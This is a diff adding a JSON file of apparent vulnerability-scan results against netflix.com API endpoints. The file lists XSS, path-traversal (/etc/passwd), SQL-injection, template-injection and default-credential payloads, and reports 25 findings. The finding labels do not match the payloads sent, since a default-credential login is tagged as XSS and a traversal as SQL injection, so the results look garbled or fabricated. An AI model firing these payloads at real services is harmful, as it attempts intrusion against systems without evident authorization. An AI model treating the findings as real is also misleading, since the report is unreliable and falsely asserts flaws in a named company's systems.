@@ -1,0 +1,1134 @@
+{
+  "timestamp": 1797300276.5152822,
+  "base_url": "https://www.netflix.com",
+  "endpoints_tested": 11,
+  "payloads_per_endpoint": 7,
+  "total_requests": 77,
+  "vulnerabilities_found": 25,
+  "vulnerabilities": [
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.10613557972795525,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "SQL Injection",
+      "response_time": 0.3969196562738151,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.15109001769983121,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "SSTI",
+      "response_time": 0.45082970834299874,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.11709829346724435,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.13377635957707326,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.12377044034500498,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.2902747509451209,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Stored)",
+      "response_time": 0.3516063409634004,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.1307933942630043,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "SQL Injection",
+      "response_time": 0.20836417257202833,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Broken Authentication",
+      "response_time": 0.2661905198983086,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Stored)",
+      "response_time": 0.21237193790631778,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.45636384538461217,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.4058284217077255,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.35383159803415887,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.37545942149336153,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "Broken Authentication",
+      "response_time": 0.41457987186259115,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.14849329349854018,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "SSTI",
+      "response_time": 0.21772054516942485,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.38014324451006454,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.4240024875784294,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.29612968989526944,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Stored)",
+      "response_time": 0.13783526612298147,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 200,
+      "vulnerability": "SQL Injection",
+      "response_time": 0.12132172431387792,
+      "data_exposed": false
+    }
+  ],
+  "all_results": [
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 403,
+      "vulnerability": null,
+      "response_time": 0.40443159187580413,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.1631114301913793,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.10613557972795525,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.195827557449946,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "SQL Injection",
+      "response_time": 0.3969196562738151,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.15109001769983121,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/login",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.2288535335401033,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.3090215142551406,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "SSTI",
+      "response_time": 0.45082970834299874,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.11709829346724435,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.4288935732730662,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.1515051904558692,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.4423917840558139,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/signup",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.13377635957707326,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 403,
+      "vulnerability": null,
+      "response_time": 0.36363324413563003,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.4014227115888793,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.12377044034500498,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.3266434487429505,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 500,
+      "vulnerability": null,
+      "response_time": 0.12992467421469153,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.2902747509451209,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/profiles",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.25082059004819013,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.19612365831181433,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Stored)",
+      "response_time": 0.3516063409634004,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.1307933942630043,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.16565343627379214,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.4431618454338707,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.38503323034342296,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/recommendations",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "SQL Injection",
+      "response_time": 0.20836417257202833,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Broken Authentication",
+      "response_time": 0.2661905198983086,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 403,
+      "vulnerability": null,
+      "response_time": 0.47226388456082524,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.4169499998878766,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.31055846535509624,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Stored)",
+      "response_time": 0.21237193790631778,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 500,
+      "vulnerability": null,
+      "response_time": 0.1208242044655227,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/search",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.14901772417281892,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.20426522679432824,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 403,
+      "vulnerability": null,
+      "response_time": 0.17915611407937904,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.45135819349538775,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.45636384538461217,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.11988234357060641,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.10036184754792106,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/shakti/v1/playback",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 500,
+      "vulnerability": null,
+      "response_time": 0.20960839139369114,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.4058284217077255,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.2782225871746389,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.16996672967567317,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.35383159803415887,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.347740390133069,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.22382591289394843,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/login",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.22688577581243444,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 403,
+      "vulnerability": null,
+      "response_time": 0.38003744660418437,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.36433049641181126,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.26887259322033275,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.34197325979288795,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.37545942149336153,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.15265807342162138,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/api/nq/v1/mobile/profiles",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "Broken Authentication",
+      "response_time": 0.41457987186259115,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.39491040306302716,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.14849329349854018,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.4219402420547548,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "SSTI",
+      "response_time": 0.21772054516942485,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.11207619831004108,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 403,
+      "vulnerability": null,
+      "response_time": 0.4646795255083316,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/lists",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": "Information Disclosure",
+      "response_time": 0.38014324451006454,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.19248724142636398,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.25210902642829414,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 500,
+      "vulnerability": null,
+      "response_time": 0.17368936097587273,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 200,
+      "vulnerability": "Path Traversal",
+      "response_time": 0.4240024875784294,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.16986707636059323,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.4161746434252106,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/series",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.4079985017169513,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "email": "test@example.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": null,
+      "response_time": 0.4268623367497836,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "email": "admin'--",
+        "password": "admin'--"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Reflected)",
+      "response_time": 0.29612968989526944,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "email": "<script>alert(1)</script>@test.com",
+        "password": "test"
+      },
+      "response_code": 200,
+      "vulnerability": "XSS (Stored)",
+      "response_time": 0.13783526612298147,
+      "data_exposed": true
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "email": "{{7*7}}@test.com",
+        "password": "{{7*7}}"
+      },
+      "response_code": 400,
+      "vulnerability": null,
+      "response_time": 0.49521139616777654,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "email": "../../../../etc/passwd",
+        "password": "test"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.2662382995644264,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "username": "admin",
+        "password": "admin"
+      },
+      "response_code": 200,
+      "vulnerability": "SQL Injection",
+      "response_time": 0.12132172431387792,
+      "data_exposed": false
+    },
+    {
+      "endpoint": "/pathfinder/v1/movies",
+      "payload": {
+        "user": "administrator",
+        "pass": "password123"
+      },
+      "response_code": 401,
+      "vulnerability": null,
+      "response_time": 0.28739739176802,
+      "data_exposed": false
+    }
+  ]
+}
